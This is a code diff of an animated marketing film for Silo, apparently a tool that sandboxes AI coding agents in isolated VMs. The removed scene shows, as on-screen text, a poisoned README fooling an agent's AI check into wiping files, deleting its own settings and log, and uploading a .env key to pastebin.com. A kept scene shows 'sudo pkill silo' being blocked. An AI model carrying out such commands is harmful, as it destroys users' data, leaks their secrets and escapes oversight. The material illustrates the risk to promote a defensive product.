+            <div><span class="st-pill st-pill-amber">Step one</span></div>
           </div>
         </div>
 
-        <!-- BEAT B: Prompts off on your laptop — 3 rapid failures (wipe, edit checks, leak keys) -->
-        <div id="h-beat-b" style="position:absolute;inset:0;visibility:hidden;opacity:0;">
-          <div style="position:absolute;top:50px;left:96px;right:96px;text-align:center;">
-            <h2 class="st-serif" style="font-size:58px;">Prompts off on your laptop: <span style="color:var(--st-bad);">one tricked command hits everything.</span></h2>
+        <!-- Bottom Bridge Strip -->
+        <div id="h-bridge" class="st-card-amber" style="position:absolute;left:96px;right:96px;top:604px;padding:24px 34px;display:grid;grid-template-columns:1fr auto 1fr;align-items:center;gap:28px;">
+          <div id="h-b-left" style="display:flex;align-items:center;justify-content:space-between;gap:16px;">
+            <div style="display:flex;align-items:center;gap:14px;">
+              ${E.svgIcon('terminal', 24, 'var(--st-ok)')}
+              <span style="font-size:24px;font-weight:600;color:var(--st-ink);">Disposable computer</span>
+            </div>
+            <span class="st-pill st-pill-ok">full access</span>
           </div>
 
-          <div id="h-laptop" class="st-card" style="position:absolute;left:96px;top:162px;width:1304px;height:716px;padding:26px 32px;border-color:var(--st-bad-border);overflow:hidden;display:flex;flex-direction:column;gap:20px;">
-            <div id="h-breach-glow" style="position:absolute;inset:0;pointer-events:none;background:radial-gradient(ellipse 840px 480px at 80% 62%, var(--st-breach-glow), transparent 72%);opacity:0;"></div>
+          <span class="st-mono" style="font-size:28px;font-weight:600;color:var(--st-accent);">→</span>
 
-            <div style="display:flex;align-items:center;justify-content:space-between;padding-bottom:16px;border-bottom:1px solid var(--st-line);position:relative;z-index:2;">
-              <div style="display:flex;align-items:center;gap:14px;">
-                ${E.svgIcon('terminal', 23, 'var(--st-bad)')}
-                <span class="st-mono" style="font-size:20px;font-weight:600;letter-spacing:0.05em;">YOUR LAPTOP · PROMPTS OFF</span>
-              </div>
-              <div style="display:flex;gap:10px;">
-                <span class="st-pill st-pill-muted">Your files</span>
-                <span class="st-pill st-pill-muted">Local rules</span>
-                <span class="st-pill st-pill-bad">Real keys (.env)</span>
-              </div>
+          <div id="h-b-right" style="display:flex;align-items:center;justify-content:space-between;gap:16px;">
+            <div style="display:flex;align-items:center;gap:14px;">
+              ${E.SILO_MARK(26)}
+              <span style="font-size:24px;font-weight:600;color:var(--st-ink);">Control outside</span>
             </div>
-
-            <div class="st-well" style="padding:14px 20px;font-family:var(--mono);font-size:20px;color:var(--st-muted);display:flex;justify-content:space-between;position:relative;z-index:2;">
-              <span># agent reads poisoned README.md in repo...</span>
-              <span class="st-pill st-pill-violet" id="h-ai-pill">AI CHECK · FOOLED → ALLOWED</span>
-            </div>
-
-            <!-- 3 cascading real failures stacked cleanly one after the other -->
-            <div style="display:flex;flex-direction:column;justify-content:flex-start;gap:18px;position:relative;z-index:2;">
-              <div id="h-f1" class="st-card" style="padding:20px 24px;border-color:var(--st-bad-border);display:flex;align-items:center;justify-content:space-between;gap:16px;">
-                <div style="display:flex;align-items:center;gap:16px;">
-                  ${E.svgIcon('trash', 24, 'var(--st-bad)')}
-                  <div>
-                    <div class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-ink);"><span style="color:var(--st-bad);">$</span> rm -rf ~/Documents/q4-plan</div>
-                    <div style="font-size:19px;color:var(--st-muted);margin-top:3px;">Wipes personal or company files on your laptop</div>
-                  </div>
-                </div>
-                <span class="st-pill st-pill-bad">FILES WIPED</span>
-              </div>
-
-              <div id="h-f2" class="st-card" style="padding:20px 24px;border-color:var(--st-bad-border);display:flex;align-items:center;justify-content:space-between;gap:16px;">
-                <div style="display:flex;align-items:center;gap:16px;">
-                  ${E.svgIcon('eye', 24, 'var(--st-bad)')}
-                  <div>
-                    <div class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-ink);"><span style="color:var(--st-bad);">$</span> rm .claude/settings.json &amp;&amp; truncate -s 0 agent.log</div>
-                    <div style="font-size:19px;color:var(--st-muted);margin-top:3px;">Switches off local checks &amp; erases its own log</div>
-                  </div>
-                </div>
-                <span class="st-pill st-pill-bad">CHECKS EDITED</span>
-              </div>
-
-              <div id="h-f3" class="st-card-bad" style="padding:22px 24px;display:flex;align-items:center;justify-content:space-between;gap:16px;">
-                <div style="display:flex;align-items:center;gap:16px;">
-                  ${E.svgIcon('key', 24, 'var(--st-bad)')}
-                  <div>
-                    <div class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-ink);"><span style="color:var(--st-bad);">$</span> curl pastebin.com/upload -d @.env</div>
-                    <div style="font-size:19px;color:var(--st-bad);font-weight:500;margin-top:3px;">API_KEY=sk_live_9f2a•••• — real key uploaded off disk</div>
-                  </div>
-                </div>
-                <span class="st-pill st-pill-bad">KEY LEAKED</span>
-              </div>
-            </div>
-          </div>
-
-          <!-- Animated exfil wire + flying red packet -> pastebin.com -->
-          <svg width="1920" height="1080" viewBox="0 0 1920 1080" style="position:absolute;inset:0;pointer-events:none;z-index:12;" aria-hidden="true">
-            <line id="h-exfil-wire" x1="1400" y1="628" x2="1526" y2="628" stroke="var(--st-bad)" stroke-width="4" stroke-dasharray="8 6"/>
-            <g id="h-exfil-pkt">
-              <rect x="1370" y="601" width="152" height="54" rx="12" fill="var(--st-svg-bad)" stroke="var(--st-bad)" stroke-width="2.2"/>
-              <text x="1446" y="635" text-anchor="middle" fill="var(--st-bad)" font-family="IBM Plex Mono" font-size="19" font-weight="600">sk_live_••</text>
-            </g>
-          </svg>
-
-          <div id="h-dest" class="st-card-bad" style="position:absolute;right:96px;top:460px;width:296px;height:336px;padding:24px 22px;display:flex;flex-direction:column;justify-content:space-between;z-index:10;">
-            <div style="display:flex;align-items:center;gap:10px;">
-              ${E.svgIcon('globe', 24, 'var(--st-bad)')}
-              <span class="st-mono" style="font-size:21px;font-weight:600;color:var(--st-bad);">pastebin.com</span>
-            </div>
-            <div class="st-well" style="padding:16px;display:flex;flex-direction:column;gap:8px;">
-              <span style="font-size:20px;font-weight:600;color:var(--st-ink);">Upload received</span>
-              <span class="st-mono" style="font-size:19px;color:var(--st-bad);">sk_live_9f2a••••</span>
-              <span style="font-size:19px;color:var(--st-muted);">Production API key</span>
-            </div>
-            <span class="st-pill st-pill-bad" style="justify-content:center;">EXPOSED</span>
+            <span class="st-pill st-pill-amber">Silo</span>
           </div>
         </div>
       `;
 
-      const beatA = root.querySelector<HTMLElement>('#h-beat-a');
-      const beatB = root.querySelector<HTMLElement>('#h-beat-b');
-      const modals = [1, 2, 3, 4].map((i) => root.querySelector<HTMLElement>(`#h-m${i}`));
-      const glow = root.querySelector<HTMLElement>('#h-breach-glow');
-      const f1 = root.querySelector<HTMLElement>('#h-f1');
-      const f2 = root.querySelector<HTMLElement>('#h-f2');
-      const f3 = root.querySelector<HTMLElement>('#h-f3');
-      const exfilWire = root.querySelector('#h-exfil-wire');
-      const exfilPkt = root.querySelector<SVGElement>('#h-exfil-pkt');
-      const dest = root.querySelector<HTMLElement>('#h-dest');
+      const hdr = root.querySelector<HTMLElement>('#h-hdr');
+      const s1 = root.querySelector<HTMLElement>('#h-s1');
+      const s2 = root.querySelector<HTMLElement>('#h-s2');
+      const s3 = root.querySelector<HTMLElement>('#h-s3');
+      const s4 = root.querySelector<HTMLElement>('#h-s4');
+      const p2 = root.querySelector<HTMLElement>('#h-p2');
+      const bridge = root.querySelector<HTMLElement>('#h-bridge');
+      const bRight = root.querySelector<HTMLElement>('#h-b-right');
 
-      return (lt, _gt, mt) => {
-        const cam = E.evalCamera(lt, [
-          { t: 0, x: 960, y: 540, z: 1.0 },
-          { t: l1, x: 960, y: 540, z: 1.03 },
-          { t: l1 + 0.6, x: 960, y: 540, z: 1.0 },
-          { t: meta.duration, x: 975, y: 548, z: 1.02 },
-        ]);
-        E.setCamera(cam.x, cam.y, cam.z);
-
-        E.beat(beatA, lt, 0.0, l1 - 0.15, { inDur: 0.4, outDur: 0.38, yIn: 14, yOut: -16 });
-        modals.forEach((m, idx) => {
-          const t0 = l0 + 0.25 + idx * 0.68;
-          const u = E.P(lt, t0, 0.48, E.easeOutQuint);
-          const op = E.P(lt, t0, 0.26, E.easeOutCubic);
-          E.setOp(m, op);
-          E.setTf(m, `translate3d(0, ${E.lerp(18, 0, u).toFixed(2)}px, 0) scale(${E.lerp(0.96, 1, u).toFixed(4)})`);
-        });
-
-        E.beat(beatB, lt, l1 - 0.05, null, { inDur: 0.48, yIn: 16 });
-        E.reveal(f1, lt, l1 + 2.6, { x: -16, y: 0, dur: 0.45 });
-        E.reveal(f2, lt, l1 + 4.35, { x: -16, y: 0, dur: 0.45 });
-        E.reveal(f3, lt, l1 + 5.75, { x: -16, y: 0, dur: 0.45 });
-
-        const breach = E.P(lt, l1 + 5.9, 0.65, E.easeOutQuint);
-        E.setOp(glow, breach * (0.85 + 0.15 * Math.sin(mt * 5.2)));
-
-        const fly = E.P(lt, l1 + 6.1, 1.0, E.easeOutCubic);
-        E.setStrokeDraw(exfilWire, 180, fly);
-        E.setOp(exfilPkt, fly > 0.02 && fly < 0.96 ? 1 : 0);
-        E.setTf(exfilPkt, `translate3d(${E.lerp(-25, 130, fly).toFixed(2)}px, 0, 0)`);
-        E.reveal(dest, lt, l1 + 6.35, { x: 22, y: 0, dur: 0.5 });
+      return (lt) => {
+        E.reveal(hdr, lt, 0.0, { y: 14, dur: 0.45 });
+        E.reveal(s1, lt, l0, { y: 16, dur: 0.45 });
+        E.reveal(s2, lt, l0 + 2.2, { y: 16, dur: 0.45 });
+        const selfPolice = E.P(lt, l0 + 3.8, 0.4, E.easeOutQuint);
+        E.setClass(p2, selfPolice > 0.5 ? 'st-pill st-pill-bad' : 'st-pill st-pill-violet');
+        E.setText(p2, selfPolice > 0.5 ? 'Self-policing' : 'Model check');
+        E.reveal(s3, lt, l0 + 5.6, { y: 16, dur: 0.45 });
+        E.reveal(bridge, lt, l1 - 0.05, { y: 16, dur: 0.48 });
+        E.reveal(s4, lt, l1 + 3.9, { y: 16, dur: 0.45 });
+        E.reveal(bRight, lt, l1 + 4.4, { x: 14, y: 0, dur: 0.45 });
       };
     },
 
@@ -735,31 +663,31 @@ export const teaserFilm: FilmModule = {
       const l1 = LS(meta, 1);
 
       root.innerHTML = `
-        <div style="position:absolute;inset:0;display:grid;grid-template-columns:0.84fr 1.26fr;align-items:center;padding:54px 96px 100px 96px;gap:34px;">
+        <div style="position:absolute;inset:0;display:grid;grid-template-columns:0.84fr 1.26fr;align-items:center;padding:46px 96px 150px 96px;gap:34px;">
           <div id="f-copy">
             <div style="margin-bottom:18px;">
-              <span class="st-pill st-pill-amber">${E.SILO_MARK(20)} Runs locally on your Mac</span>
+              <span class="st-pill st-pill-amber">${E.SILO_MARK(20)} On your own machines</span>
             </div>
             <h2 class="st-serif" style="font-size:66px;line-height:1.08;margin-bottom:30px;">Silo moves control <span class="st-serif-gold">outside.</span></h2>
             <div id="f-pills" style="display:flex;flex-direction:column;align-items:flex-start;gap:14px;">
-              <span class="st-pill st-pill-ok" style="font-size:20px;padding:11px 22px;">${E.svgIcon('monitor', 19, 'var(--st-ok)')} Dedicated macOS or Linux VM</span>
-              <span class="st-pill st-pill-amber" style="font-size:20px;padding:11px 22px;">${E.svgIcon('shield', 19, 'var(--st-accent-hi)')} Full admin inside · zero reach outside</span>
-              <span class="st-pill st-pill-info" style="font-size:20px;padding:11px 22px;">${E.svgIcon('lock', 19, 'var(--st-info)')} Your files, keys &amp; logins stay isolated</span>
+              <span class="st-pill st-pill-ok" style="font-size:20px;padding:11px 22px;">${E.svgIcon('monitor', 19, 'var(--st-ok)')} Isolated macOS or Linux</span>
+              <span class="st-pill st-pill-amber" style="font-size:20px;padding:11px 22px;">${E.svgIcon('shield', 19, 'var(--st-accent-hi)')} Full admin inside</span>
+              <span class="st-pill st-pill-info" style="font-size:20px;padding:11px 22px;">${E.svgIcon('lock', 19, 'var(--st-info)')} Zero reach outside</span>
             </div>
           </div>
 
-          <div id="f-mac" style="position:relative;border:2px dashed var(--st-line-hi);border-radius:28px;background:var(--st-svg-bg);padding:24px 26px;height:820px;display:flex;flex-direction:column;justify-content:space-between;">
+          <div id="f-mac" style="position:relative;border:2px dashed var(--st-line-hi);border-radius:28px;background:var(--st-svg-bg);padding:24px 26px;height:790px;display:flex;flex-direction:column;justify-content:flex-start;gap:16px;">
             <div style="display:flex;align-items:center;justify-content:space-between;">
-              <span class="st-mono" style="font-size:20px;font-weight:600;letter-spacing:0.06em;color:var(--st-muted);">YOUR MAC</span>
+              <span class="st-mono" style="font-size:20px;font-weight:600;letter-spacing:0.06em;color:var(--st-muted);">YOUR MACHINE</span>
               <div id="f-locked" style="display:flex;gap:10px;">
-                <span class="st-pill st-pill-amber" style="font-size:19px;padding:7px 14px;">${E.svgIcon('lock', 16, 'var(--st-accent-hi)')} Your files</span>
-                <span class="st-pill st-pill-amber" style="font-size:19px;padding:7px 14px;">${E.svgIcon('key', 16, 'var(--st-accent-hi)')} Real keys</span>
+                <span class="st-pill st-pill-amber" style="font-size:19px;padding:7px 14px;">${E.svgIcon('lock', 16, 'var(--st-accent-hi)')} Files</span>
+                <span class="st-pill st-pill-amber" style="font-size:19px;padding:7px 14px;">${E.svgIcon('key', 16, 'var(--st-accent-hi)')} API keys</span>
                 <span class="st-pill st-pill-amber" style="font-size:19px;padding:7px 14px;">${E.svgIcon('lock', 16, 'var(--st-accent-hi)')} Logins</span>
               </div>
             </div>
 
-            <div style="flex:1;display:flex;align-items:center;justify-content:center;">
-              <svg width="920" height="660" viewBox="0 0 920 660" style="overflow:visible;max-width:100%;height:auto;">
+            <div style="flex:1;min-height:0;display:flex;align-items:center;justify-content:center;">
+              <svg width="920" height="660" viewBox="0 0 920 660" style="overflow:visible;max-width:100%;max-height:100%;height:auto;">
                 <defs>
                   <radialGradient id="fHaloV3" cx="50%" cy="50%" r="50%">
                     <stop offset="0%" style="stop-color:var(--st-accent);stop-opacity:0.20"/>
@@ -775,23 +703,22 @@ export const teaserFilm: FilmModule = {
                 <rect id="f-impact" x="108" y="38" width="704" height="588" rx="52" fill="none" stroke="var(--st-accent)" stroke-width="7" opacity="0"/>
 
                 <g id="f-out-lbl">
-                  <rect x="278" y="20" width="364" height="52" rx="26" fill="var(--st-svg-bg)" stroke="var(--st-accent)" stroke-width="2"/>
-                  <text x="460" y="53" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="20" font-weight="600" letter-spacing="1">SILO · ENFORCED OUTSIDE</text>
+                  <rect x="324" y="20" width="272" height="52" rx="26" fill="var(--st-svg-bg)" stroke="var(--st-accent)" stroke-width="2"/>
+                  <text x="460" y="53" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="20" font-weight="600" letter-spacing="1">SILO · OUTSIDE</text>
                 </g>
 
                 <!-- Slate Agent Computer with LIVE sudo proof -->
                 <g id="f-inner">
                   <rect x="206" y="130" width="508" height="404" rx="26" fill="var(--st-svg-surface)" stroke="var(--st-line-hi)" stroke-width="2.2" stroke-dasharray="8 6"/>
-                  <text x="460" y="192" text-anchor="middle" fill="var(--st-ink)" font-size="34" font-weight="600">Agent's Computer</text>
-                  <text x="460" y="230" text-anchor="middle" fill="var(--st-muted)" font-size="21">macOS or Linux virtual machine</text>
+                  <text x="460" y="202" text-anchor="middle" fill="var(--st-ink)" font-size="34" font-weight="600">Isolated computer</text>
 
-                  <rect x="242" y="260" width="436" height="114" rx="14" fill="var(--st-svg-well)" stroke="var(--st-line-hi)" stroke-width="1.6"/>
-                  <text id="f-cmd-ok" x="266" y="302" fill="var(--st-ink)" font-family="IBM Plex Mono" font-size="20">$ sudo apt install sqlite3 <tspan fill="var(--st-ok)" font-weight="600"> ✓</tspan></text>
-                  <text id="f-cmd-pkill" x="266" y="346" fill="var(--st-bad)" font-family="IBM Plex Mono" font-size="22" font-weight="600">$ sudo pkill silo</text>
+                  <rect x="242" y="236" width="436" height="126" rx="14" fill="var(--st-svg-well)" stroke="var(--st-line-hi)" stroke-width="1.6"/>
+                  <text id="f-cmd-ok" x="266" y="284" fill="var(--st-ink)" font-family="IBM Plex Mono" font-size="20">$ sudo apt install sqlite3 <tspan fill="var(--st-ok)" font-weight="600"> ✓</tspan></text>
+                  <text id="f-cmd-pkill" x="266" y="332" fill="var(--st-bad)" font-family="IBM Plex Mono" font-size="22" font-weight="600">$ sudo pkill silo</text>
 
                   <g id="f-thud">
-                    <rect x="242" y="402" width="436" height="62" rx="14" fill="var(--st-svg-amber)" stroke="var(--st-accent)" stroke-width="2.2"/>
-                    <text x="460" y="440" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="20" font-weight="600">UNREACHABLE · SILO RUNS OUTSIDE</text>
+                    <rect x="242" y="394" width="436" height="64" rx="14" fill="var(--st-svg-amber)" stroke="var(--st-accent)" stroke-width="2.2"/>
+                    <text x="460" y="433" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="20" font-weight="600">UNREACHABLE · OUTSIDE</text>
                   </g>
                 </g>
 
@@ -863,25 +790,25 @@ export const teaserFilm: FilmModule = {
         E.reveal(mac, lt, l0, { y: 16, dur: 0.55 });
         E.reveal(inner, lt, l0 + 0.15, { scale: 0.96, y: 0, dur: 0.55 });
 
-        const ringP = E.P(lt, l0 + 0.55, 1.35, E.easeOutQuint);
+        const ringP = E.P(lt, l0 + 0.35, 1.15, E.easeOutQuint);
         E.setOp(outerBg, ringP * 0.52);
         E.setStrokeDraw(outerRing, 2560, ringP);
         E.setOp(halo, ringP * (0.85 + 0.15 * Math.sin(mt * 2.5)));
-        E.reveal(outLbl, lt, l0 + 1.15, { y: -12, dur: 0.5 });
-        E.reveal(locked, lt, l0 + 1.5, { y: -10, dur: 0.5 });
-        E.reveal(pills, lt, l1, { y: 16, dur: 0.55 });
+        E.reveal(outLbl, lt, l0 + 0.85, { y: -12, dur: 0.45 });
+        E.reveal(locked, lt, l0 + 1.15, { y: -10, dur: 0.45 });
+        E.reveal(pills, lt, l1, { y: 16, dur: 0.5 });
 
-        E.reveal(pNet, lt, l1 + 0.5, { x: 16, y: 0, dur: 0.45 });
-        E.reveal(pRec, lt, l1 + 0.85, { x: -16, y: 0, dur: 0.45 });
-        E.reveal(pDisk, lt, l1 + 1.2, { x: -16, y: 0, dur: 0.45 });
-        E.reveal(pSec, lt, l1 + 1.55, { x: 16, y: 0, dur: 0.45 });
+        E.reveal(pNet, lt, l1 + 0.35, { x: 16, y: 0, dur: 0.42 });
+        E.reveal(pRec, lt, l1 + 0.65, { x: -16, y: 0, dur: 0.42 });
+        E.reveal(pDisk, lt, l1 + 0.95, { x: -16, y: 0, dur: 0.42 });
+        E.reveal(pSec, lt, l1 + 1.25, { x: 16, y: 0, dur: 0.42 });
 
         // Live sudo proof right on "full admin power inside, zero reach outside"
-        E.reveal(cmdOk, lt, l1 + 4.3, { y: 6, dur: 0.35 });
-        const cuePkill = l1 + 6.0;
+        E.reveal(cmdOk, lt, l1 + 3.6, { y: 6, dur: 0.35 });
+        const cuePkill = l1 + 4.9;
         E.reveal(cmdPkill, lt, cuePkill, { y: 6, dur: 0.35 });
-        E.reveal(thud, lt, cuePkill + 0.45, { scale: 0.94, y: 0, dur: 0.42 });
-        E.setOp(impact, E.pulse(lt, cuePkill + 0.55, 0.5) * 0.95);
+        E.reveal(thud, lt, cuePkill + 0.4, { scale: 0.94, y: 0, dur: 0.4 });
+        E.setOp(impact, E.pulse(lt, cuePkill + 0.5, 0.48) * 0.95);
 
         const rp = ((mt * 0.72) % 1 + 1) % 1;
         E.setAttr(netPulse, 'r', (10 + rp * 20).toFixed(3));
@@ -897,31 +824,31 @@ export const teaserFilm: FilmModule = {
       const l0 = LS(meta, 0);
 
       root.innerHTML = `
-        <div id="c-hdr" style="position:absolute;top:52px;left:100px;right:100px;text-align:center;">
-          <h2 class="st-serif" style="font-size:58px;">Full speed inside. <span class="st-serif-gold">Your Mac stays untouched.</span></h2>
+        <div id="c-hdr" style="position:absolute;top:66px;left:100px;right:100px;text-align:center;">
+          <h2 class="st-serif" style="font-size:58px;">Full speed, <span class="st-serif-gold">their own screen.</span></h2>
         </div>
 
-        <div id="c-frame" class="st-card-amber" style="position:absolute;left:96px;right:96px;top:158px;height:612px;padding:24px 28px;border-radius:24px;display:grid;grid-template-columns:0.96fr 1.12fr;gap:26px;">
+        <div id="c-frame" class="st-card-amber" style="position:absolute;left:96px;right:96px;top:176px;height:644px;padding:26px 28px;border-radius:24px;display:grid;grid-template-columns:0.96fr 1.12fr;gap:26px;">
           <!-- Left: Linux VM running Docker + tests -->
-          <div class="st-card" style="padding:24px 26px;display:flex;flex-direction:column;justify-content:space-between;">
+          <div class="st-card" style="padding:24px 26px;display:flex;flex-direction:column;justify-content:flex-start;gap:18px;">
             <div style="display:flex;justify-content:space-between;align-items:center;">
               <div style="display:flex;align-items:center;gap:12px;">
                 ${E.svgIcon('terminal', 24, 'var(--st-ok)')}
-                <span style="font-size:25px;font-weight:600;">Your agents · Linux VM</span>
+                <span style="font-size:25px;font-weight:600;">Linux</span>
               </div>
-              <span class="st-pill st-pill-ok">Docker · full admin</span>
+              <span class="st-pill st-pill-ok">Docker</span>
             </div>
 
-            <div class="st-well" style="padding:20px 22px;flex:1;margin:16px 0;font-family:var(--mono);font-size:20px;line-height:1.78;color:var(--st-code-ink);display:flex;flex-direction:column;justify-content:space-between;">
+            <div class="st-well" style="flex:1;padding:22px 24px;font-family:var(--mono);font-size:20px;line-height:1.82;color:var(--st-code-ink);display:flex;flex-direction:column;justify-content:flex-start;gap:28px;">
               <div>
                 <div id="c-t1"><span style="color:var(--st-ok);">$</span> sudo apt-get install -y sqlite3</div>
-                <div id="c-t2" style="color:var(--st-ok);">✓ installed · zero prompts</div>
-                <div id="c-t3" style="margin-top:12px;"><span style="color:var(--st-ok);">$</span> docker compose up -d &amp;&amp; npm test</div>
-                <div id="c-t4" style="color:var(--st-ok);">✓ 148 passed · containers live</div>
+                <div id="c-t2" style="color:var(--st-ok);">✓ sqlite3 installed</div>
+                <div id="c-t3" style="margin-top:14px;"><span style="color:var(--st-ok);">$</span> docker compose up -d &amp;&amp; npm test</div>
+                <div id="c-t4" style="color:var(--st-ok);">✓ 148 passed</div>
               </div>
               <div>
                 <div style="display:flex;justify-content:space-between;font-size:19px;color:var(--st-muted);margin-bottom:8px;">
-                  <span>TEST SUITE</span>
+                  <span>TESTS</span>
                   <span id="c-pct">0%</span>
                 </div>
                 <div style="height:8px;border-radius:999px;background:var(--st-svg-bar-track);overflow:hidden;">
@@ -930,43 +857,42 @@ export const teaserFilm: FilmModule = {
               </div>
             </div>
 
-            <div id="c-tools" class="st-well" style="padding:13px 18px;display:flex;align-items:center;justify-content:space-between;">
-              <span class="st-mono" style="font-size:19px;color:var(--st-ink);">Claude Code · Codex · any CLI agent</span>
-              <span class="st-pill st-pill-muted">your tools</span>
+            <div id="c-tools" class="st-well" style="padding:14px 20px;display:flex;align-items:center;justify-content:center;">
+              <span class="st-mono" style="font-size:19px;color:var(--st-muted);">Claude Code · Codex · SSH</span>
             </div>
           </div>
 
           <!-- Right: Agent's own screen — Browser E2E + Xcode / iOS Simulator -->
-          <div class="st-card-info" style="padding:24px 26px;display:flex;flex-direction:column;">
-            <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:16px;">
+          <div class="st-card-info" style="padding:24px 26px;display:flex;flex-direction:column;justify-content:flex-start;gap:16px;">
+            <div style="display:flex;justify-content:space-between;align-items:center;">
               <div style="display:flex;align-items:center;gap:12px;">
                 ${E.svgIcon('monitor', 24, 'var(--st-info)')}
-                <span style="font-size:25px;font-weight:600;">Agent's own screen · macOS VM</span>
+                <span style="font-size:25px;font-weight:600;">macOS</span>
               </div>
-              <span class="st-pill st-pill-info">Browser · Xcode · iOS</span>
+              <span class="st-pill st-pill-info">Own screen</span>
             </div>
 
             <div class="st-well" style="position:relative;flex:1;overflow:hidden;background:var(--st-svg-desktop-bg);">
               <!-- Mini browser -->
-              <div style="position:absolute;left:20px;top:22px;width:510px;height:412px;border-radius:14px;background:var(--st-surface);border:1.5px solid var(--st-line-hi);overflow:hidden;">
+              <div style="position:absolute;left:20px;top:22px;width:510px;height:430px;border-radius:14px;background:var(--st-surface);border:1.5px solid var(--st-line-hi);overflow:hidden;">
                 <div style="height:44px;padding:0 14px;background:var(--st-svg-window-head);border-bottom:1px solid var(--st-line);display:flex;align-items:center;gap:10px;">
                   <span style="width:9px;height:9px;border-radius:50%;background:var(--st-svg-chrome-dot);"></span>
                   <span style="width:9px;height:9px;border-radius:50%;background:var(--st-svg-chrome-dot);"></span>
                   <span class="st-mono" style="font-size:19px;color:var(--st-muted);background:var(--st-well);padding:4px 12px;border-radius:6px;flex:1;">localhost:3000/checkout</span>
                 </div>
                 <div style="padding:24px;">
-                  <div style="font-size:24px;font-weight:600;margin-bottom:14px;">Browser E2E check</div>
+                  <div style="font-size:24px;font-weight:600;margin-bottom:14px;">Checkout</div>
                   <div style="height:12px;width:74%;border-radius:6px;background:var(--st-svg-bar-track);margin-bottom:12px;"></div>
                   <div style="height:12px;width:52%;border-radius:6px;background:var(--st-svg-bar-track);opacity:0.7;margin-bottom:28px;"></div>
-                  <div id="c-vbtn" style="display:inline-flex;padding:12px 22px;border-radius:10px;background:var(--st-info-wash-strong);border:1.6px solid var(--st-info-border);font-family:var(--mono);font-size:20px;color:var(--st-info);">
-                    Run browser test
+                  <div id="c-vbtn" style="display:inline-flex;padding:12px 24px;border-radius:10px;background:var(--st-info-wash-strong);border:1.6px solid var(--st-info-border);font-family:var(--mono);font-size:20px;color:var(--st-info);">
+                    Pay $49
                   </div>
-                  <div id="c-vpass" style="margin-top:20px;font-family:var(--mono);font-size:21px;font-weight:600;color:var(--st-ok);opacity:0;">✓ Checkout E2E passed</div>
+                  <div id="c-vpass" style="margin-top:22px;font-family:var(--mono);font-size:21px;font-weight:600;color:var(--st-ok);opacity:0;">✓ E2E passed</div>
                 </div>
               </div>
 
               <!-- Live iOS Simulator -->
-              <div style="position:absolute;right:20px;top:22px;width:254px;height:412px;border-radius:28px;background:var(--st-surface-soft);border:2px solid var(--st-line-hi);padding:16px 14px;display:flex;flex-direction:column;justify-content:space-between;">
+              <div style="position:absolute;right:20px;top:22px;width:254px;height:430px;border-radius:28px;background:var(--st-surface-soft);border:2px solid var(--st-line-hi);padding:16px 14px;display:flex;flex-direction:column;justify-content:space-between;">
                 <div style="width:54px;height:6px;border-radius:99px;background:var(--st-svg-chrome-dot);margin:0 auto;"></div>
                 <div style="flex:1;margin:14px 0;border-radius:16px;background:var(--st-surface);border:1px solid var(--st-line);padding:14px;display:flex;flex-direction:column;justify-content:space-between;">
                   <div class="st-mono" style="font-size:19px;font-weight:600;color:var(--st-info);">iOS Simulator</div>
@@ -975,7 +901,7 @@ export const teaserFilm: FilmModule = {
                     <div style="height:10px;width:80%;border-radius:5px;background:var(--st-svg-bar-track);"></div>
                     <div style="height:10px;width:58%;border-radius:5px;background:var(--st-svg-bar-track);"></div>
                   </div>
-                  <div id="c-ios-btn" style="height:48px;border-radius:10px;background:var(--st-info-wash-strong);border:1.5px solid var(--st-info-border);display:flex;align-items:center;justify-content:center;font-family:var(--mono);font-size:19px;font-weight:600;color:var(--st-info);">Tap Pay</div>
+                  <div id="c-ios-btn" style="height:48px;border-radius:10px;background:var(--st-info-wash-strong);border:1.5px solid var(--st-info-border);display:flex;align-items:center;justify-content:center;font-family:var(--mono);font-size:19px;font-weight:600;color:var(--st-info);">Pay</div>
                 </div>
                 <div style="width:68px;height:4px;border-radius:99px;background:var(--st-svg-chrome-dot);margin:0 auto;"></div>
               </div>
@@ -985,17 +911,6 @@ export const teaserFilm: FilmModule = {
                 <path d="M5 3l14 9-6.5 1.5L9 20z" fill="var(--st-accent)" stroke="var(--st-cursor-stroke)" stroke-width="1.6"/>
               </svg>
             </div>
-          </div>
-        </div>
-
-        <div style="position:absolute;left:96px;right:96px;top:794px;display:grid;grid-template-columns:1fr 1fr;gap:26px;">
-          <div id="c-b1" class="st-card-soft" style="padding:20px 28px;display:flex;align-items:center;justify-content:space-between;">
-            <div style="display:flex;align-items:center;gap:14px;">${E.svgIcon('monitor', 24, 'var(--st-ok)')}<span style="font-size:23px;font-weight:600;">Your Mac's screen &amp; mouse</span></div>
-            <span class="st-pill st-pill-ok">always yours</span>
-          </div>
-          <div id="c-b2" class="st-card-soft" style="padding:20px 28px;display:flex;align-items:center;justify-content:space-between;">
-            <div style="display:flex;align-items:center;gap:14px;">${E.svgIcon('lock', 24, 'var(--st-accent-hi)')}<span style="font-size:23px;font-weight:600;">Your Mac's files &amp; logins</span></div>
-            <span class="st-pill st-pill-amber">unreachable</span>
           </div>
         </div>
       `;
@@ -1010,8 +925,6 @@ export const teaserFilm: FilmModule = {
       const vbtn = root.querySelector<HTMLElement>('#c-vbtn');
       const vpass = root.querySelector<HTMLElement>('#c-vpass');
       const iosBtn = root.querySelector<HTMLElement>('#c-ios-btn');
-      const b1 = root.querySelector<HTMLElement>('#c-b1');
-      const b2 = root.querySelector<HTMLElement>('#c-b2');
 
       return (lt) => {
         const cam = E.evalCamera(lt, [
@@ -1029,11 +942,11 @@ export const teaserFilm: FilmModule = {
         E.setTf(bar, `scaleX(${bp.toFixed(4)})`);
         E.setText(pct, `${Math.round(bp * 100)}%`);
 
-        // Cursor clicks browser test (2.5s), then taps iOS Simulator Pay button (5.3s)
+        // Cursor clicks browser Pay (2.5s), then taps iOS Simulator Pay button (4.8s)
         const uA = E.P(lt, l0 + 0.7, 1.65, E.easeInOutQuart);
         const uB = E.P(lt, l0 + 3.4, 1.75, E.easeInOutQuart);
-        const cx = E.lerp(E.lerp(360, 148, uA), 705, uB);
